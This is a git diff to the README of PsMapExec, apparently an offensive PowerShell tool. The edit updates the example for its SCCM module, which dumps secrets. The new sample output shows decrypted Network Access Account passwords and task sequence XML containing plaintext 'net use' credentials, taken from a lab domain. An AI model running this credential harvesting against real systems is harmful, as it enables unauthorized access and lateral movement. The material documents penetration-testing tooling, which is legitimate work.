@@ -1205,8 +1205,6 @@ Administrator:aad3b435b51404eeaad3b435b51404ee:2b576acbe6bcfda7294d6bd18041b8fe:
 
 Dumps local SCCM secrets for Network Access Account credentials and Task sequence data. Collected information is automatically parsed and organized where it will be stored in `$PWD\PME\SCCM\`.
 
-Uses a stripped down and revised version of [SharpSCCM](https://github.com/Mayyhem/SharpSCCM) for execution.
-
 ### Supported Methods
 
 * SMB
@@ -1236,34 +1234,129 @@ PsMapExec WMI -Targets "All" -Ticket [doI..] -Module SCCM
 ```
 > Example Output
 ```
-PS > PsMapExec smb -Targets servers -Module sccm -ShowOutput
+PS > PsMapExec WinRM -Targets sccm-distro -Module sccm -ShowOutput
 
-SMB   10.2.10.10      DC01.ludus.domain           Windows Server 2022 Standard Evaluation   [*] NOT SCCM CLIENT
-SMB   10.2.10.14      sccm-mgmt.ludus.domain      Windows Server 2022 Standard Evaluation   [+] SUCCESS
+WinRM   10.2.10.12      sccm-distro.ludus.domain   Windows Server 2022 Standard Evaluation   [+] SUCCESS
 
-[+] Connecting to \\127.0.0.1\root\ccm\policy\Machine\ActualConfig
+< -- Snip -- >
 
-[+]  DPAPI SYSTEM
-    full: 7468A655BE5B9D8AFB05866251389119506DE6092C2A269AE52DD08B3BFD6E0EC7361372E5BFB869
-     m/u: 7468A655BE5B9D8AFB05866251389119506DE609 / 2C2A269AE52DD08B3BFD6E0EC7361372E5BFB869
-
-[+] master key cache:
-    {3ba46d27-0d59-4ee4-96be-a1ccefe6036b}:F7624E9F780D77C799D60BE0EC7C4051036FAECD
-    {9c19c98d-c55d-491a-973f-0310a02edfa1}:91175FC0DDE056145177563A109A121F22A52913
-    {b37296da-3786-4418-be43-ea11c8532f4c}:EDA916CA9231BB03B9A066168701A4E8E9F81978
-    {83171779-27c2-4763-9200-5bfea3be01d0}:8233DAEEA7C51CF70B546D2DD163FF547A2B714A
-    {a201902b-ec3e-4c14-9f1a-ba17d3988e80}:F475E3789DA3467B7512A18E5FDD24DA6F12B3CC
-    {da0a32dd-5c22-405c-b5d8-93e2cfe2bd38}:19E146F2634D998C1D11D15199891716BB3D5416
-
+[+] Found 2 Network Access Account(s)
 [+] Decrypting network access account credentials
+
+    guidMasterKey    : {ea477cba-d82d-48e4-8ee2-d99a8740c7df}
+    size             : 266
+    flags            : 0x00000000
+    algHash/algCrypt : 32782 (CALG_SHA_512) / 26128 (CALG_AES_256)
+    description      :
+    guidMasterKey    : {ea477cba-d82d-48e4-8ee2-d99a8740c7df}
+    size             : 250
+    flags            : 0x00000000
+    algHash/algCrypt : 32782 (CALG_SHA_512) / 26128 (CALG_AES_256)
+    description      :
+
 
     Network Access Username: ludus\sccm_naa_2
     Network Access Password: password123
 
+
+    guidMasterKey    : {ea477cba-d82d-48e4-8ee2-d99a8740c7df}
+    size             : 250
+    flags            : 0x00000000
+    algHash/algCrypt : 32782 (CALG_SHA_512) / 26128 (CALG_AES_256)
+    description      :
+    guidMasterKey    : {ea477cba-d82d-48e4-8ee2-d99a8740c7df}
+    size             : 250
+    flags            : 0x00000000
+    algHash/algCrypt : 32782 (CALG_SHA_512) / 26128 (CALG_AES_256)
+    description      :
+
+
     Network Access Username: ludus\sccm_naa
     Network Access Password: Password123
 
+
+[+] Found 2 Task Sequence(s)
+[+] Decrypting Task Sequences
+
+    guidMasterKey    : {ea477cba-d82d-48e4-8ee2-d99a8740c7df}
+    size             : 8042
+    flags            : 0x00000000
+    algHash/algCrypt : 32782 (CALG_SHA_512) / 26128 (CALG_AES_256)
+    description      :
+
+
+[+]    Task Sequence:
+
+
+<sequence version="3.10">
+  <step type="SMS_TaskSequence_RunPowerShellScriptAction" name="Run PowerShell Script" description=""
+runIn="WinPEandFullOS" successCodeList="0 3010" retryCount="0" runFromNet="false">
+    <action>OSDRunPowerShellScript.exe</action>
+    <defaultVarList>
+      <variable name="OSDRunPowerShellScriptExecutionPolicy" property="ExecutionPolicy">AllSigned</variable>
+      <variable name="OSDRunPowerShellScriptOutputVariableName" property="OutputVariableName">
+      </variable>
+      <variable name="OSDRunPowerShellScriptParameters" property="Parameters">
+      </variable>
+      <variable name="_SMSTSRunPowerShellAsUser" property="RunAsUser">false</variable>
+      <variable name="OSDRunPowerShellScriptSourceScript" property="SourceScript">//4kA <--Snip --> </variable>
+      <variable name="OSDRunPowerShellScriptSuccessCodes" property="SuccessCodes" hidden="true">0 3010</variable>
+      <variable name="SMSTSRunPowerShellUserName" property="UserName">
+      </variable>
+      <variable name="SMSTSRunPowerShellWorkingDirectory" property="WorkingDirectory">
+      </variable>
+    </defaultVarList>
+  </step>
+  <step type="SMS_TaskSequence_RunCommandLineAction" name="Map Second Network Drive" description=""
+runIn="WinPEandFullOS" successCodeList="0 3010" retryCount="0" runFromNet="false">
+    <action>smsswd.exe /run: powershell.exe /c net use Z: \\fileserver\adminshare /user:DOMAIN\saccount
+Str0ngPASSW0rd___{{"}}</action>
+    <defaultVarList>
+      <variable name="CommandLine" property="CommandLine" hidden="true">powershell.exe /c net use Z:
+\\fileserver\adminshare /user:DOMAIN\saccount Str0ngPASSW0rd___{{"}}</variable>
+      <variable name="SMSTSDisableWow64Redirection" property="DisableWow64Redirection">false</variable>
+      <variable name="SMSTSRunCommandLineOutputVariableName" property="OutputVariableName">
+      </variable>
+      <variable name="_SMSTSRunCommandLineAsUser" property="RunAsUser">false</variable>
+      <variable name="SuccessCodes" property="SuccessCodes" hidden="true">0 3010</variable>
+    </defaultVarList>
+  </step>
+  <step type="SMS_TaskSequence_RunCommandLineAction" name="Map network drive" description="" runIn="WinPEandFullOS"
+successCodeList="0 3010" retryCount="0" runFromNet="false">
+    <action>smsswd.exe /run: cmd.exe /c net use Z: \\fileserver\adminshare /user:DOMAIN\saccount P@ssw0rd123!</action>
+    <defaultVarList>
+      <variable name="CommandLine" property="CommandLine" hidden="true">cmd.exe /c net use Z: \\fileserver\adminshare
+/user:DOMAIN\saccount P@ssw0rd123!</variable>
+      <variable name="SMSTSDisableWow64Redirection" property="DisableWow64Redirection">false</variable>
+      <variable name="SMSTSRunCommandLineOutputVariableName" property="OutputVariableName">
+      </variable>
+      <variable name="_SMSTSRunCommandLineAsUser" property="RunAsUser">false</variable>
+      <variable name="SuccessCodes" property="SuccessCodes" hidden="true">0 3010</variable>
+    </defaultVarList>
+  </step>
+</sequence>
+
+
 < -- Snip -->
+```
+
+### Parsing
+PsMapExec will attempt to automatically parse extracted data to give an overview of interesting snippets.
+> Example Output (Parsing)
+```
+Parsing Results
+
+-[sccm-distro.ludus.domain]-
+
+Task Sequences
+Directory Path  : C:\Users\domainadmin\PME\SCCM\sccm-distro.ludus.domain
+Task Sequences  : Found 2 Task Sequences and saved to XML
+Possible Creds  : TaskSequence_0.xml, TaskSequence_1.xml <--- check for creds!
+
+Network Access Accounts
+NAA File Path   : C:\Users\domainadmin\PME\SCCM\sccm-distro.ludus.domain\NAA-Credentials.txt
+NAA Credentials : ludus\sccm_naa:Password123
+NAA Credentials : ludus\sccm_naa_2:password123
 ```
 &nbsp;
 
